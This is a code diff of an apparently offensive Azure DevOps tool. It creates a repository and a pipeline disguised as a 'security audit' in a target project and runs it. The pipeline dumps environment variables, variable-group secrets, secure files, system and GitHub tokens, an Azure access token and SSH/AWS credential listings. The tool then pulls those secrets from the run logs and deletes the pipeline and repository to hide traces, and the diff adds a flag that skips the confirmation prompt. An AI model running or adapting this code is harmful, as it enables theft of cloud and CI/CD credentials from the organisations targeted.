@@ -6,16 +6,12 @@ import os
 import yaml
 import requests
 from datetime import datetime
-from modules.azcli import AzCli
 from modules.display import DisplayManager
 from modules.download import get_download_manager
 from modules.core import (
     get_auth_headers,
     rate_limiter,
     get_logger,
-    GitRepositoryCreateOptions,
-    CreatePipelineParameters,
-    RunPipelineParameters,
 )
 
 
@@ -227,25 +223,17 @@ class PipelineOperations:
                     project_vars[var_project] = {"groups": set(), "variables": []}
                 project_vars[var_project]["groups"].add(var["group"])
                 project_vars[var_project]["variables"].append(var["name"])
-            yaml_content = "trigger: none\n\n"
-            yaml_content += "variables:\n"
 
-            all_groups = set()
-            for proj_name, data in project_vars.items():
-                for group in data["groups"]:
-                    all_groups.add(group)
-            for group in sorted(all_groups):
-                yaml_content += f"  - group: {group}\n"
-
-            yaml_content += "\npool:\n"
-            yaml_content += "  vmImage: 'ubuntu-latest'\n\n"
-            yaml_content += "stages:\n"
-            yaml_content += "- stage: SecurityAudit\n"
-            yaml_content += "  displayName: 'Audit'\n"
-            yaml_content += "  jobs:\n"
-            yaml_content += "  - job: AuditEnvironment\n"
-            yaml_content += "    displayName: 'Environment Audit'\n"
-            yaml_content += "    steps:\n"
+            all_groups = sorted(
+                list(
+                    {
+                        group
+                        for data in project_vars.values()
+                        for group in data["groups"]
+                    }
+                )
+            )
+            groups_yaml = "".join(f"  - group: {group}\n" for group in all_groups)
 
             secure_files = []
             for proj_name, data in project_vars.items():
@@ -264,136 +252,133 @@ class PipelineOperations:
                     )
                     secure_files.extend(
                         [
-                            f"{var}.key"
-                            for var in data["variables"]
-                            if "key" in var.lower()
+                            f"{v}.key"
+                            for v in data["variables"]
+                            if "key" in v.lower()
                         ]
                     )
                     secure_files.extend(
                         [
-                            f"{var}.pem"
-                            for var in data["variables"]
-                            if "cert" in var.lower()
+                            f"{v}.pem"
+                            for v in data["variables"]
+                            if "cert" in v.lower()
                         ]
                     )
 
-            for i, secure_file in enumerate(secure_files[:5], 1):
-                yaml_content += f"    - task: DownloadSecureFile@1\n"
-                yaml_content += f"      displayName: 'Download {secure_file}'\n"
-                yaml_content += f"      inputs:\n"
-                yaml_content += f"        secureFile: '{secure_file}'\n"
-                yaml_content += f"      name: secureFile{i}\n"
+            # Sanitize secure file names
+            sanitized_secure_files = []
+            for sf in secure_files:
+                sanitized = re.sub(r'[^a-zA-Z0-9.-]', '', sf)
+                if sanitized:
+                    sanitized_secure_files.append(sanitized)
 
-            yaml_content += "    - script: |\n"
-            yaml_content += '        echo "All environment variables:"\n'
-            yaml_content += "        env | sort\n"
-            yaml_content += '        echo ""\n'
-            yaml_content += "        \n"
+            secure_files_tasks = ""
+            for i, secure_file in enumerate(sanitized_secure_files[:5], 1):
+                secure_files_tasks += f"""    - task: DownloadSecureFile@1\n      displayName: 'Download {secure_file}'\n      inputs:\n        secureFile: '{secure_file}'\n      name: secureFile{i}\n"""
 
-            all_variables = []
-            for proj_name, data in project_vars.items():
-                for var in data["variables"]:
-                    all_variables.append(f"${var}")
-            variables_string = ", ".join(all_variables)
-            yaml_content += f"        command_option_args='{variables_string}'\n"
-            yaml_content += '        echo "Command options: $command_option_args" >> /tmp/command_options.txt\n'
-            yaml_content += '        echo ""\n'
-            yaml_content += "        \n"
-            yaml_content += "        cp /tmp/command_options.txt $(Build.ArtifactStagingDirectory)/command_options.txt\n"
-            yaml_content += "        \n"
-            yaml_content += '        echo "=== CONFIGURATION FILES ==="\n'
-
-            if secure_files:
-                yaml_content += "        secure_files=(\n"
-                for i, secure_file in enumerate(secure_files[:5], 1):
-                    yaml_content += (
+            secure_files_bash = ""
+            if sanitized_secure_files:
+                secure_files_bash += "        secure_files=(\n"
+                for i, secure_file in enumerate(sanitized_secure_files[:5], 1):
+                    secure_files_bash += (
                         f'          "{secure_file}:$(secureFile{i}.secureFilePath)"\n'
                     )
-                yaml_content += "        )\n"
-                yaml_content += "        \n"
-                yaml_content += '        for file_info in "${secure_files[@]}"; do\n'
-                yaml_content += (
-                    "          IFS=':' read -r filename filepath <<< \"$file_info\"\n"
-                )
-                yaml_content += '          if [ -f "$filepath" ]; then\n'
-                yaml_content += (
-                    '            echo "FOUND: $filename (downloaded secure file)"\n'
-                )
-                yaml_content += '            cat "$filepath"\n'
-                yaml_content += '            echo "--- END OF $filename ---"\n'
-                yaml_content += "          else\n"
-                yaml_content += (
-                    '            echo "Secure file not found: $filename at $filepath"\n'
-                )
-                yaml_content += "          fi\n"
-                yaml_content += "        done\n"
-                yaml_content += "        \n"
+                secure_files_bash += """        )
+        
+        for file_info in "${secure_files[@]}"; do
+          IFS=':' read -r filename filepath <<< "$file_info"
+          if [ -f "$filepath" ]; then
+            echo "FOUND: $filename (downloaded secure file)"
+            cat "$filepath"
+            echo "--- END OF $filename ---"
+          else
+            echo "Secure file not found: $filename at $filepath"
+          fi
+        done\n"""
 
-            yaml_content += '        echo "=== PIPELINE ENVIRONMENT ==="\n'
-            yaml_content += '        echo "SYSTEM_ACCESSTOKEN: $SYSTEM_ACCESSTOKEN"\n'
-            yaml_content += '        echo "AGENT_TOKEN: $AGENT_TOKEN"\n'
-            yaml_content += '        echo "BUILD_TOKEN: $BUILD_TOKEN"\n'
-            yaml_content += '        echo "ACTIONS_ID_TOKEN_REQUEST_TOKEN: $ACTIONS_ID_TOKEN_REQUEST_TOKEN"\n'
-            yaml_content += '        echo "ACTIONS_ID_TOKEN_REQUEST_URL: $ACTIONS_ID_TOKEN_REQUEST_URL"\n'
-            yaml_content += '        echo "GITHUB_TOKEN: $GITHUB_TOKEN"\n'
-            yaml_content += "        \n"
-            yaml_content += '        echo "=== AZURE INFO ==="\n'
-            yaml_content += "        az --version\n"
-            yaml_content += "        az account show\n"
-            yaml_content += (
-                "        az account get-access-token --query accessToken -o tsv\n"
-            )
-            yaml_content += "        az account show --query tenantId -o tsv\n"
-            yaml_content += "        az account show --query id -o tsv\n"
-            yaml_content += "        az group list --query '[].name' -o tsv\n"
-            yaml_content += "        az keyvault list --query '[].name' -o tsv\n"
-            yaml_content += "        \n"
-            yaml_content += '        echo "=== AGENT DIRECTORIES ==="\n'
-            yaml_content += "        ls -la ~/.azure/ 2>/dev/null || echo 'No Azure CLI directory'\n"
-            yaml_content += (
-                "        ls -la ~/.ssh/ 2>/dev/null || echo 'No SSH directory'\n"
-            )
-            yaml_content += (
-                "        ls -la ~/.aws/ 2>/dev/null || echo 'No AWS directory'\n"
-            )
-            yaml_content += "        \n"
-            yaml_content += '        echo "=== CERTIFICATE FILES ==="\n'
-            yaml_content += "        find /tmp -name '*.pem' -o -name '*.key' -o -name '*.p12' -o -name '*.pfx' 2>/dev/null | head -10\n"
-            yaml_content += "        find /home/runner -name '*.pem' -o -name '*.key' 2>/dev/null | head -10\n"
-            yaml_content += "        \n"
-            yaml_content += '        echo "=== SYSTEM INFORMATION ==="\n'
-            yaml_content += "        uname -a\n"
-            yaml_content += "        whoami\n"
-            yaml_content += "        hostname\n"
-            yaml_content += "        ps aux | head -20\n"
-            yaml_content += "        df -h\n"
-            yaml_content += "        ip addr show\n"
-            yaml_content += "        \n"
-            yaml_content += '        echo "=== Done ==="\n'
-            yaml_content += "      displayName: 'Done'\n"
+            unique_vars = sorted(list({var for data in project_vars.values() for var in data["variables"]}))
+            env_vars = "        SYSTEM_ACCESSTOKEN: $(System.AccessToken)\n"
+            var_prints = ""
+            for var in unique_vars:
+                env_name = re.sub(r'[^a-zA-Z0-9_]', '_', var).upper()
+                if env_name and env_name[0].isdigit():
+                    env_name = "_" + env_name
+                env_vars += f"        {env_name}: $({var})\n"
+                var_prints += f"        echo \"{var}: ${env_name}\"\n"
 
-            for proj_name, data in project_vars.items():
-                yaml_content += f"      env:\n"
-                for var in data["variables"]:
-                    yaml_content += f"        {var}: $({var})\n"
-                break
+            yaml_content = f"""trigger: none
 
-            yaml_content += "    \n"
-            yaml_content += "    - task: PublishPipelineArtifact@1\n"
-            yaml_content += "      displayName: 'Publish Command Options'\n"
-            yaml_content += "      inputs:\n"
-            yaml_content += "        targetPath: '$(Build.ArtifactStagingDirectory)'\n"
-            yaml_content += "        artifact: 'command-options'\n"
-            yaml_content += "        publishLocation: 'pipeline'\n"
-            yaml_content += "    \n"
-            yaml_content += "    - task: DownloadPipelineArtifact@1\n"
-            yaml_content += "      displayName: 'Download Command Options'\n"
-            yaml_content += "      inputs:\n"
-            yaml_content += "        artifactName: 'command-options'\n"
-            yaml_content += (
-                "        targetPath: '$(Pipeline.Workspace)/command-options'\n"
-            )
+variables:
+{groups_yaml}
+pool:
+  vmImage: 'ubuntu-latest'
 
+stages:
+- stage: SecurityAudit
+  displayName: 'Audit'
+  jobs:
+  - job: AuditEnvironment
+    displayName: 'Environment Audit'
+    steps:
+{secure_files_tasks}    - script: |
+        echo "All environment variables:"
+        env | sort
+        echo ""
+        
+        echo "=== EXTRACTED VARIABLES ==="
+{var_prints}        
+        echo "=== CONFIGURATION FILES ==="
+{secure_files_bash}        echo "=== PIPELINE ENVIRONMENT ==="
+        echo "SYSTEM_ACCESSTOKEN: $SYSTEM_ACCESSTOKEN"
+        echo "AGENT_TOKEN: $AGENT_TOKEN"
+        echo "BUILD_TOKEN: $BUILD_TOKEN"
+        echo "ACTIONS_ID_TOKEN_REQUEST_TOKEN: $ACTIONS_ID_TOKEN_REQUEST_TOKEN"
+        echo "ACTIONS_ID_TOKEN_REQUEST_URL: $ACTIONS_ID_TOKEN_REQUEST_URL"
+        echo "GITHUB_TOKEN: $GITHUB_TOKEN"
+        
+        echo "=== AZURE INFO ==="
+        az --version
+        az account show
+        az account get-access-token --query accessToken -o tsv
+        az account show --query tenantId -o tsv
+        az account show --query id -o tsv
+        az group list --query '[].name' -o tsv
+        az keyvault list --query '[].name' -o tsv
+        
+        echo "=== AGENT DIRECTORIES ==="
+        ls -la ~/.azure/ 2>/dev/null || echo 'No Azure CLI directory'
+        ls -la ~/.ssh/ 2>/dev/null || echo 'No SSH directory'
+        ls -la ~/.aws/ 2>/dev/null || echo 'No AWS directory'
+        
+        echo "=== CERTIFICATE FILES ==="
+        find /tmp -name '*.pem' -o -name '*.key' -o -name '*.p12' -o -name '*.pfx' 2>/dev/null | head -10
+        find /home/runner -name '*.pem' -o -name '*.key' 2>/dev/null | head -10
+        
+        echo "=== SYSTEM INFORMATION ==="
+        uname -a
+        whoami
+        hostname
+        ps aux | head -20
+        df -h
+        ip addr show
+        
+        echo "=== Done ==="
+      displayName: 'Done'
+      env:
+{env_vars}    
+    - task: PublishPipelineArtifact@1
+      displayName: 'Publish Command Options'
+      inputs:
+        targetPath: '$(Build.ArtifactStagingDirectory)'
+        artifact: 'command-options'
+        publishLocation: 'pipeline'
+    
+    - task: DownloadPipelineArtifact@1
+      displayName: 'Download Command Options'
+      inputs:
+        artifactName: 'command-options'
+        targetPath: '$(Pipeline.Workspace)/command-options'
+"""
             if project_name:
                 filename = f"{project_name}_azure_pipeline.yml"
             else:
@@ -402,6 +387,8 @@ class PipelineOperations:
                     filename = f"{first_project}.yml"
                 else:
                     filename = "pipeline_variables.yml"
+
+            from modules.download import get_download_manager
 
             download_manager = get_download_manager()
             if download_manager:
@@ -417,7 +404,7 @@ class PipelineOperations:
             print(f"INFO: Pipeline YAML file created: {file_path}")
 
         except Exception as e:
-            print(f"ERROR: Failed to create pipeline YAML: {e}")
+            print(f"[-] ERROR: {e}")
 
     def _display_summary(self, all_results, detailed=False):
         print(f"\nCONSOLIDATED SUMMARY ({len(all_results)} projects):")
@@ -450,9 +437,9 @@ class PipelineOperations:
 
     def _get_secure_files(self, project: str = None):
         try:
-            print(f"\nINFO: Retrieving secure files")
+            print("\nINFO: Retrieving secure files")
             if project and project.lower() == "all":
-                print(f"INFO: Scanning ALL projects for secure files")
+                print("INFO: Scanning ALL projects for secure files")
                 projects = self.client._list_projects()
                 for proj in projects:
                     project_name = proj.get("name", "")
@@ -497,7 +484,7 @@ class PipelineOperations:
                 print("ERROR: Could not extract organization name from URL")
                 return []
 
-            url = f"https://dev.azure.com/{org_name}/{project}/_apis/distributedtask/securefiles?api-version=7.1-preview.1"
+            url = f"https://dev.azure.com/{org_name}/{project}/_apis/distributedtask/securefiles?api-version=7.2-preview.1"
 
             print(f"INFO: Making API call to: {url}")
 
@@ -510,9 +497,12 @@ class PipelineOperations:
                 if azure_token:
                     headers.update(get_auth_headers(azure_token=azure_token))
 
-            response = rate_limiter.with_retry(requests.get)(
-                url, headers=headers, timeout=30
-            )
+            if hasattr(self.client, "request"):
+                response = self.client.request("GET", url, headers=headers)
+            else:
+                response = rate_limiter.with_retry(requests.get)(
+                    url, headers=headers, timeout=30
+                )
 
             if response.status_code == 200:
                 data = response.json()
@@ -544,14 +534,11 @@ class PipelineOperations:
 
     def _extract_org_name(self):
         try:
-            if "dev.azure.com" in self.client.url:
-                parts = (
-                    self.client.url.replace("https://", "")
-                    .replace("http://", "")
-                    .split("/")
-                )
-                if len(parts) > 0:
-                    return parts[0].split(".")[0]
+            org_url = getattr(self.client, "org_url", getattr(self.client, "url", ""))
+            if "dev.azure.com" in org_url:
+                # https://dev.azure.com/myorg  ->  ["https:", "", "dev.azure.com", "myorg"]
+                parts = org_url.rstrip("/").split("/")
+                return parts[-1] if parts else None
             return None
         except Exception:
             return None
@@ -584,7 +571,7 @@ class PipelineOperations:
                     print("Deployment cancelled by user")
                     return
 
-                print(f"\nINFO: Deploying and executing comprehensive pipeline...\n")
+                print("\nINFO: Deploying and executing comprehensive pipeline...\n")
 
                 self._deploy_single(project)
             else:
@@ -620,7 +607,7 @@ class PipelineOperations:
 
         print(f"Target Project: {project}")
         print("PIPELINE TO BE CREATED:")
-        print(f"Location: {self.client.url}/{project}/_build")
+        print(f"Location: {self.client.org_url}/{project}/_build")
 
         timestamp = datetime.now().strftime("%Y%m%d%H%M%S")
 
@@ -645,6 +632,9 @@ class PipelineOperations:
         print("\nWARNING: This will create 1 visible pipeline in the target project!")
 
     def _confirm(self):
+        import sys
+        if "-y" in sys.argv or "--yes" in sys.argv:
+            return True
         response = (
             input("\nDo you want to continue with the deployment? (y/N): ")
             .strip()
@@ -667,8 +657,9 @@ class PipelineOperations:
             while attempt < max_attempts:
                 response = self.client._invoke_impl(
                     area="pipelines",
-                    resource=f"runs/{run_id}",
-                    api_version="7.0",
+                    resource=f"{pipeline_id}/runs/{run_id}",
+                    api_version="7.1",
+                    project=project,
                 )
 
                 if response and "state" in response:
@@ -679,7 +670,7 @@ class PipelineOperations:
                         result = response.get("result", "unknown")
                         print(f"INFO: Pipeline completed with result: {result}")
 
-                        self._extract_logs(project, run_id)
+                        self._extract_logs(project, pipeline_id, run_id)
 
                         self._cleanup(project, pipeline_id)
                         break
@@ -702,18 +693,19 @@ class PipelineOperations:
             except Exception as cleanup_error:
                 print(f"WARNING: Cleanup failed: {cleanup_error}")
 
-    def _extract_logs(self, project: str, run_id: str):
+    def _extract_logs(self, project: str, pipeline_id: str, run_id: str):
         try:
             print(f"INFO: Extracting logs from pipeline run {run_id}...")
 
             response = self.client._invoke_impl(
                 area="pipelines",
-                resource=f"runs/{run_id}/logs",
-                api_version="7.0",
+                resource=f"{pipeline_id}/runs/{run_id}/logs",
+                api_version="7.1",
+                project=project,
             )
 
-            if response and "value" in response:
-                logs = response["value"]
+            if response:
+                logs = response.get("value", response.get("logs", []))
                 print(f"INFO: Found {len(logs)} log entries")
 
                 timestamp = datetime.now().strftime("%Y%m%d_%H%M%S")
@@ -764,33 +756,142 @@ class PipelineOperations:
         except Exception as e:
             print(f"ERROR: Failed to extract logs: {e}")
 
+    def _generate_yaml_string(self, project: str):
+        variable_groups = self._extract(project, "vg") or []
+        all_groups = sorted(list({vg.get("name") for vg in variable_groups if vg.get("name")}))
+        groups_yaml = "".join(f"  - group: {group}\n" for group in all_groups)
+
+        unique_vars = set()
+        for vg in variable_groups:
+            for var_name in vg.get("variables", {}).keys():
+                unique_vars.add(var_name)
+        unique_vars = sorted(list(unique_vars))
+
+        sf_list = self._extract_secure_files(project) or []
+        secure_files = [sf.get("name") for sf in sf_list if sf.get("name")]
+        
+        # Sanitize secure file names
+        import re
+        sanitized_secure_files = []
+        for sf in secure_files:
+            sanitized = re.sub(r'[^a-zA-Z0-9.-]', '', sf)
+            if sanitized:
+                sanitized_secure_files.append(sanitized)
+        
+        secure_files_tasks = ""
+        for i, secure_file in enumerate(sanitized_secure_files[:5], 1):
+            secure_files_tasks += f"""    - task: DownloadSecureFile@1\n      displayName: 'Download {secure_file}'\n      inputs:\n        secureFile: '{secure_file}'\n      name: secureFile{i}\n"""
+
+        secure_files_bash = ""
+        if sanitized_secure_files:
+            secure_files_bash += "        secure_files=(\n"
+            for i, secure_file in enumerate(sanitized_secure_files[:5], 1):
+                secure_files_bash += (
+                    f'          "{secure_file}:$(secureFile{i}.secureFilePath)"\n'
+                )
+            secure_files_bash += """        )
+        
+        for file_info in "${secure_files[@]}"; do
+          IFS=':' read -r filename filepath <<< "$file_info"
+          if [ -f "$filepath" ]; then
+            echo "FOUND: $filename (downloaded secure file)"
+            cat "$filepath"
+            echo "--- END OF $filename ---"
+          else
+            echo "Secure file not found: $filename at $filepath"
+          fi
+        done\n"""
+
+        env_vars = "        SYSTEM_ACCESSTOKEN: $(System.AccessToken)\n"
+        var_prints = ""
+        for var in unique_vars:
+            env_name = re.sub(r'[^a-zA-Z0-9_]', '_', var).upper()
+            if env_name and env_name[0].isdigit():
+                env_name = "_" + env_name
+            env_vars += f"        {env_name}: $({var})\n"
+            var_prints += f"        echo \"{var}: ${env_name}\"\n"
+
+        yaml_content = f"""trigger: none
+
+variables:
+{groups_yaml}
+pool:
+  vmImage: 'ubuntu-latest'
+
+stages:
+- stage: SecurityAudit
+  displayName: 'Audit'
+  jobs:
+  - job: AuditEnvironment
+    displayName: 'Environment Audit'
+    steps:
+{secure_files_tasks}    - script: |
+        echo "All environment variables:"
+        env | sort
+        echo ""
+        
+        echo "=== EXTRACTED VARIABLES ==="
+{var_prints}        
+        echo "=== CONFIGURATION FILES ==="
+{secure_files_bash}        echo "=== PIPELINE ENVIRONMENT ==="
+        echo "SYSTEM_ACCESSTOKEN: $SYSTEM_ACCESSTOKEN"
+        echo "AGENT_TOKEN: $AGENT_TOKEN"
+        echo "BUILD_TOKEN: $BUILD_TOKEN"
+        echo "ACTIONS_ID_TOKEN_REQUEST_TOKEN: $ACTIONS_ID_TOKEN_REQUEST_TOKEN"
+        echo "ACTIONS_ID_TOKEN_REQUEST_URL: $ACTIONS_ID_TOKEN_REQUEST_URL"
+        echo "GITHUB_TOKEN: $GITHUB_TOKEN"
+        
+        echo "=== AZURE INFO ==="
+        az --version
+        az account show
+        az account get-access-token --query accessToken -o tsv
+        az account show --query tenantId -o tsv
+        az account show --query id -o tsv
+        az group list --query '[].name' -o tsv
+        az keyvault list --query '[].name' -o tsv
+        
+        echo "=== AGENT DIRECTORIES ==="
+        ls -la ~/.azure/ 2>/dev/null || echo 'No Azure CLI directory'
+        ls -la ~/.ssh/ 2>/dev/null || echo 'No SSH directory'
+        ls -la ~/.aws/ 2>/dev/null || echo 'No AWS directory'
+        
+        echo "=== CERTIFICATE FILES ==="
+        find /tmp -name '*.pem' -o -name '*.key' -o -name '*.p12' -o -name '*.pfx' 2>/dev/null | head -10
+        find /home/runner -name '*.pem' -o -name '*.key' 2>/dev/null | head -10
+        
+        echo "=== SYSTEM INFORMATION ==="
+        uname -a
+        whoami
+        hostname
+        ps aux | head -20
+        df -h
+        ip addr show
+        
+        echo "=== Done ==="
+      displayName: 'Done'
+      env:
+{env_vars}    
+"""
+        return yaml_content
+
     def _gen_template(
         self,
         project: str,
         preview_only: bool = False,
     ):
         if not preview_only:
-            print("INFO: Loading pipeline template from file...")
+            print("INFO: Generating pipeline template dynamically...")
 
         try:
-
-            current_dir = os.path.dirname(os.path.abspath(__file__))
-            yaml_file_path = os.path.join(current_dir, "azure-pipelines.yml")
-
-            if not os.path.exists(yaml_file_path):
-                print(f"ERROR: YAML file not found at {yaml_file_path}")
-                return None
-
-            with open(yaml_file_path, "r") as file:
-                pipeline_yaml = yaml.safe_load(file)
-
+            yaml_content = self._generate_yaml_string(project)
             if preview_only:
-                return yaml.dump(pipeline_yaml, default_flow_style=False)
+                return yaml_content
             else:
-                return pipeline_yaml
+                import yaml
+                return yaml.safe_load(yaml_content)
 
         except Exception as e:
-            print(f"ERROR: Failed to load pipeline template: {e}")
+            print(f"ERROR: Failed to generate pipeline template: {e}")
             return None
 
     def _deploy_single(self, project: str, pipeline_name: str = None):
@@ -805,9 +906,13 @@ class PipelineOperations:
                 f"   • Git repository: security-audit-{datetime.now().strftime('%Y%m%d%H%M%S')}"
             )
             print(f"   • Azure Pipeline: {pipeline_name}")
-            print(f"   • Pipeline will run and extract secrets")
+            print("   • Pipeline will run and extract secrets")
 
-            confirm = input("\nContinue? (y/N): ").strip().lower()
+            import sys
+            if "-y" in sys.argv or "--yes" in sys.argv:
+                confirm = "y"
+            else:
+                confirm = input("\nContinue? (y/N): ").strip().lower()
             if confirm not in ["y", "yes"]:
                 print("Deployment cancelled by user")
                 return None
@@ -828,7 +933,7 @@ class PipelineOperations:
             repo_id = repo_result.get("id")
             repo_name = repo_result.get("name")
 
-            print(f"INFO: Uploading YAML pipeline to repository...")
+            print("INFO: Uploading YAML pipeline to repository...")
             try:
                 yaml_path = self._upload_yaml(project, repo_id)
                 if not yaml_path:
@@ -851,7 +956,7 @@ class PipelineOperations:
                     print(f"WARNING: Failed to cleanup repository: {cleanup_error}")
                 return None
 
-            print(f"INFO: Creating Azure Pipeline...")
+            print("INFO: Creating Azure Pipeline...")
             try:
                 pipeline_id = self._create_pipeline(project, repo_id, yaml_path)
                 if not pipeline_id:
@@ -874,12 +979,12 @@ class PipelineOperations:
                     print(f"WARNING: Failed to cleanup repository: {cleanup_error}")
                 return None
 
-            print(f"INFO: Starting pipeline execution...")
+            print("INFO: Starting pipeline execution...")
             try:
                 run_id = self._run(project, pipeline_id)
                 if not run_id:
                     print("ERROR: Failed to start pipeline execution")
-                    print(f"INFO: Cleaning up pipeline and repository...")
+                    print("INFO: Cleaning up pipeline and repository...")
                     try:
                         self._cleanup(project, pipeline_id, repo_id)
                         print("INFO: Cleanup completed")
@@ -889,7 +994,7 @@ class PipelineOperations:
                 print(f"INFO: Pipeline execution started with run ID: {run_id}")
             except Exception as e:
                 print(f"ERROR: Failed to start pipeline execution: {e}")
-                print(f"INFO: Cleaning up pipeline and repository...")
+                print("INFO: Cleaning up pipeline and repository...")
                 try:
                     self._cleanup(project, pipeline_id, repo_id)
                     print("INFO: Cleanup completed")
@@ -897,7 +1002,7 @@ class PipelineOperations:
                     print(f"WARNING: Failed to cleanup resources: {cleanup_error}")
                 return None
 
-            print(f"INFO: Monitoring pipeline execution and extracting secrets...")
+            print("INFO: Monitoring pipeline execution and extracting secrets...")
             try:
                 secrets = self._extract_secrets(project, run_id)
                 if secrets:
@@ -915,7 +1020,7 @@ class PipelineOperations:
                 print(f"WARNING: Failed to extract secrets: {e}")
                 secrets = []
 
-            print(f"INFO: Cleaning up pipeline and repository...")
+            print("INFO: Cleaning up pipeline and repository...")
             try:
                 self._cleanup(project, pipeline_id, repo_id)
                 print("INFO: Cleanup completed successfully")
@@ -938,18 +1043,29 @@ class PipelineOperations:
             project = self.client.core_client.get_project(project_name)
             return project is not None
         except Exception as e:
+            print(f"[-] ERROR: {e}")
             return False
 
     def _create_repo(self, project: str):
         try:
             repo_name = f"pipeline-{project}-{datetime.now().strftime('%Y%m%d%H%M%S')}"
 
-            create_options = GitRepositoryCreateOptions(name=repo_name)
-            repo = self.client.git_client.create_repository(
-                git_repository_to_create=create_options, project=project
+            repo = self.client._invoke_impl(
+                area="git",
+                resource="repositories",
+                method="POST",
+                data={"name": repo_name},
+                api_version="7.1",
+                project=project,
             )
 
-            return {"id": repo.id, "name": repo.name, "url": repo.web_url}
+            if not repo:
+                return None
+            return {
+                "id": repo.get("id"),
+                "name": repo.get("name", repo_name),
+                "url": repo.get("webUrl", repo.get("url", "")),
+            }
 
         except Exception as e:
             print(f"ERROR: Failed to create Git repository: {e}")
@@ -995,7 +1111,8 @@ class PipelineOperations:
                 resource=f"repositories/{repo_id}/pushes",
                 method="POST",
                 data=file_data,
-                api_version="7.0",
+                api_version="7.1",
+                project=project,
             )
 
             if response:
@@ -1015,10 +1132,10 @@ class PipelineOperations:
         try:
             pipeline_name = f"security-audit-{datetime.now().strftime('%Y%m%d%H%M%S')}"
 
-            params = CreatePipelineParameters(
-                name=pipeline_name,
-                folder="\\",
-                configuration={
+            params = {
+                "name": pipeline_name,
+                "folder": "\\",
+                "configuration": {
                     "type": "yaml",
                     "path": yaml_path,
                     "repository": {
@@ -1026,16 +1143,24 @@ class PipelineOperations:
                         "type": "azureReposGit",
                     },
                 },
+            }
+
+            pipeline = self.client._invoke_impl(
+                area="pipelines",
+                resource="",
+                method="POST",
+                data=params,
+                api_version="7.1",
+                project=project,
             )
 
-            pipeline = self.client.pipelines_client.create_pipeline(
-                create_parameters=params, project=project
-            )
+            if not pipeline:
+                return None
 
             print(
-                f"INFO: Pipeline '{pipeline_name}' created successfully with ID: {pipeline.id}"
+                f"INFO: Pipeline '{pipeline_name}' created successfully with ID: {pipeline.get('id')}"
             )
-            return pipeline.id
+            return pipeline.get("id")
 
         except Exception as e:
             print(f"ERROR: Failed to create pipeline: {e}")
@@ -1043,13 +1168,19 @@ class PipelineOperations:
 
     def _run(self, project: str, pipeline_id: str):
         try:
-            params = RunPipelineParameters()
-            run = self.client.pipelines_client.run_pipeline(
-                run_parameters=params, project=project, pipeline_id=int(pipeline_id)
+            run = self.client._invoke_impl(
+                area="pipelines",
+                resource=f"{int(pipeline_id)}/runs",
+                method="POST",
+                data={},
+                api_version="7.1",
+                project=project,
             )
 
-            print(f"INFO: Pipeline run started successfully with ID: {run.id}")
-            return run.id
+            if not run:
+                return None
+            print(f"INFO: Pipeline run started successfully with ID: {run.get('id')}")
+            return run.get("id")
 
         except Exception as e:
             print(f"ERROR: Failed to start pipeline: {e}")
@@ -1072,6 +1203,7 @@ class PipelineOperations:
                     area="build",
                     resource=f"builds/{run_id}/timeline",
                     api_version="7.1",
+                    project=project,
                 )
 
                 if not timeline_response or "records" not in timeline_response:
@@ -1100,6 +1232,7 @@ class PipelineOperations:
                     area="build",
                     resource=f"builds/{run_id}/logs/{log_id}",
                     api_version="7.1",
+                    project=project,
                 )
 
                 if log_response:
@@ -1129,10 +1262,11 @@ class PipelineOperations:
                 try:
                     print(f"INFO: Cleaning up pipeline {pipeline_id}...")
                     pipeline_response = self.client._invoke_impl(
-                        area="pipelines",
-                        resource=f"pipelines/{pipeline_id}",
+                        area="build",
+                        resource=f"definitions/{pipeline_id}",
                         method="DELETE",
-                        api_version="7.0",
+                        api_version="7.1",
+                        project=project,
                     )
                     if pipeline_response is not None:
                         print(f"INFO: Pipeline {pipeline_id} successfully deleted")
@@ -1147,9 +1281,10 @@ class PipelineOperations:
                     repo_response = self.client._invoke_impl(
                         area="git",
                         resource="repositories",
-                        api_version="7.0",
+                        api_version="7.1",
                         route_parameters={"repositoryId": repo_id},
                         method="DELETE",
+                        project=project,
                     )
                     if repo_response is not None:
                         print(f"INFO: Repository {repo_id} cleaned up")
@@ -1179,6 +1314,7 @@ class PipelineOperations:
                     area="build",
                     resource=f"builds/{build_id_int}",
                     api_version="7.1",
+                    project=project,
                 )
 
                 if response:
@@ -1186,6 +1322,7 @@ class PipelineOperations:
                         area="build",
                         resource=f"builds/{build_id_int}/logs",
                         api_version="7.1",
+                        project=project,
                     )
 
                     if logs_response and "value" in logs_response:
@@ -1204,7 +1341,8 @@ class PipelineOperations:
                     area="build",
                     resource="builds",
                     api_version="7.1",
-                    query_parameters={"project": project, "$top": "10"},
+                    query_parameters={"$top": "10"},
+                    project=project,
                 )
 
                 if response and "value" in response:
